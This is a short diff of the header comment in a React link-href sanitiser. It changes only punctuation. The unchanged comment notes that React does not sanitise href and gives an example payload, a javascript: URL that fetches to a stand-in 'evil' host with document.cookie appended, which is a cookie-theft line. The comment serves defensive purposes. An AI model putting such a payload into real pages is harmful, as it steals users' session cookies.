@@ -1,4 +1,4 @@
-// HEAVEN — link-href sanitiser.
+// HEAVEN: link-href sanitiser.
 //
 // React does NOT sanitise the `href` attribute, so a value like
 // `javascript:fetch('//evil/'+document.cookie)` rendered as <a href={value}>
